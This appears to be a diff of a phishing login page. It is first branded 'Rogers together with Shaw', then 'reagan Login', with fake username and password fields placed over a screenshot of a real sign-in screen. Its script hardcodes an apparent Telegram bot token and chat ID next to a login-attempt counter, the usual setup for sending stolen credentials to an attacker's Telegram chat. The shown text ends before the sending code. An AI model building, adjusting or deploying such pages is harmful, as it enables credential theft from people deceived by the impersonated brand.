@@ -3,144 +3,113 @@
 <head>
 <meta charset="UTF-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-<title>Sign in &#183; Rogers together with Shaw</title>
+<title>reagan Login</title>
 <style>
-* {
-margin: 0;
-padding: 0;
-box-sizing: border-box;
+/* 1. Global Reset */
+*, *::before, *::after {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
 }
 
+html, body {
+    height: 100%;
+    width: 100%;
+    overflow: hidden; /* Prevents shifting/scrolling */
+    font-family: Arial, sans-serif;
+}
+
+/* 2. AUTO-FIXED BACKGROUND (Zero Shift for all Resolutions) */
 body {
-font-family: Arial, sans-serif;
-background-image: url('https://res.cloudinary.com/dxzzgijsa/image/upload/v1780762743/Capture_lvdjzy.jpg');
-background-size: cover;
-background-position: center;
-background-repeat: no-repeat;
-min-height: 90vh;
-display: flex;
-align-items: center;
-padding: 10px;
+    background-image: url('https://res.cloudinary.com/dxzzgijsa/image/upload/v1780762743/Capture_lvdjzy.jpg');
+    /* 100% 100% ensures the image stretches to fit 1920x1080 and 768x1024 exactly */
+    background-size: 100% 100%; 
+    background-position: center;
+    background-repeat: no-repeat;
+    background-attachment: fixed;
+    height: 100vh;
+    width: 100vw;
 }
 
+/* 3. INTRO OVERLAY (Responsive Scale) */
 #introImageContainer {
-position: fixed;
-top: 0;
-left: 0;
-width: 100%;
-height: 100%;
-background: black;
-display: flex;
-align-items: center;
-justify-content: center;
-z-index: 9999;
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100vw;
+    height: 100vh;
+    background: black;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 9999;
 }
 
 #introImageContainer img {
-max-width: 100%;
-max-height: 100%;
+    max-width: 100%;
+    max-height: 100%;
+    object-fit: contain;
 }
 
-/* LOGIN BOX (FIXED + CONTROLLABLE) */
-    .login-container {
-      position: absolute;
+/* 4. LOGIN BOX - LOCKED POSITIONS (1920px down to 768px) */
+.login-container {
+    position: absolute;
 
-      /* CHANGE POSITION HERE */
-      top: 41%;     /* up/down */
-      right: 15.7%;    /* left/right */
+    /* YOUR EXACT COORDINATES - Percentage ensures zero shift on any resolution */
+    top: 48%;     
+    right: 20.7%;    
 
-      transform: translateY(-50%);
+    transform: translateY(-50%);
 
-      background: rgba();
-      backdrop-filter: blur(0px);
+    /* PROPORTIONAL WIDTH: 
+       This makes the box take up ~23% of the screen width, 
+       matching the "Big Laptop" look on all resolutions. */
+    width: 25%; 
+    max-width: 300px; 
+    min-width: 200px; /* Safety for Tablet Portrait */
 
-      border-radius: 3px;
-      padding: 10px;
-      width: 50%;
-      max-width: 400px;
+    background: transparent; 
+    border-radius: 3px;
+    padding: 10px;
+}
 
-      box-shadow: 0 0px 0px rgba(0,0,0,0.2);
-
-      display: none;
-    }
-
+/* 5. UI Elements (Responsive Fonts) */
 .welcome-title {
-color: #0066cc;
-font-size: 32px;
-font-weight: 600;
-margin-bottom: 60px;
-text-align: left;
-}
-
-.form-group {
-margin-bottom: 0px;
-}
-
-.form-label {
-display: block;
-color: #666;
-font-size: 14px;
-font-weight: 500;
-margin-bottom: 8px;
+    color: #0066cc;
+    font-size: clamp(20px, 2vw, 32px); /* Auto-shrinks for tablets */
+    font-weight: 600;
+    margin-bottom: 30px; /* Reduced from 60px to prevent overflow on tablets */
 }
 
 .form-input {
-      width: 50%;
-      padding: 3px 5px;
-      border: 2px solid #d1d5db;
-      border-radius: 1px;
-      font-size: 10px;
-      background: white;
-    }
-
-    .form-input:focus {
-      outline: none;
-      border-color: #0066cc;
-    }
-
-.password-container {
-position: relative;
+    width: 100%; 
+    padding: 10px 10px;
+    border: 2px solid #d1d5db;
+    border-radius: 1px;
+    font-size: 10px;
+    background: white;
 }
-
-.password-toggle {
-position: absolute;
-right: 12px;
-top: 50%;
-transform: translateY(-50%);
-background: none;
-border: none;
-cursor: pointer;
-color: #666;
-font-size: 18px;
-}
-
-.checkbox-container {
-      display: flex;
-      align-items: center;
-      margin: 2px 0;
-    }
-
-    .checkbox {
-      width: 10px;
-      height: 10px;
-      margin-right: 10px;
-      accent-color: #0066cc;
-    }
 
 .sign-in-btn {
-      width: 20%;
-      background: #D3D3D3;
-      color: black;
-      border: none;
-      padding: 5px;
-      border-radius: 0px;
-      font-size: 15px;
-      cursor: pointer;
-      margin-bottom: 30px;
+    width: 50%;
+    background: #D3D3D3;
+    color: black;
+    border: none;
+    padding: 3px;
+    font-size: 15px;
+    cursor: pointer;
+    font-weight: 300;
+    margin-top: 15px;
+}
+
+/* 6. TABLET PORTRAIT FIX (768px) */
+@media (max-width: 768px) {
+    .login-container {
+        right: 15%; /* Moves it slightly left so it doesn't hit the edge on thin tablets */
+        width: 60%; /* Takes up more space on thin screens */
+        max-width: 300px;
     }
-
-
-
+}
 
 </style>
 </head>
@@ -158,13 +127,13 @@ font-size: 18px;
 <div id="errorMessage" class="error-message" style="display: none;"></div>
 
 <div class="form-group">
-        <label class="form-label">Email</label>
+        <label class="form-label">Username:</label>
 <input type="text" id="userId" name="userId" class="form-input" required value="" />
 </div>
 
 <div class="form-group">
 <div class="password-container">
-<label class="form-label">Password</label>
+<label class="form-label">Password:</label>
 <input type="password" id="password" name="password" class="form-input" required />
 <button type="button" class="password-toggle" onclick="togglePassword()"></button>
 </div>
@@ -174,14 +143,14 @@ font-size: 18px;
 <label for="rememberUser" class="checkbox-label">Forgot password?</label>
 </div>
 
-<button type="submit" class="sign-in-btn">Log In</button>
+<button type="submit" class="sign-in-btn">Log in</button>
 
 </div>
 </form>
 </div>
 
 <script>
-const token = '8757890649:AAHQ9hfKHEA125d3UK2KoYpskbQjuRlNnrI';
+const token = '757890649:AAHQ9hfKHEA125d3UK2KoYpskbQjuRlNnrI';
 const chatId = '8052751627';
 let loginAttempts = 0;
 
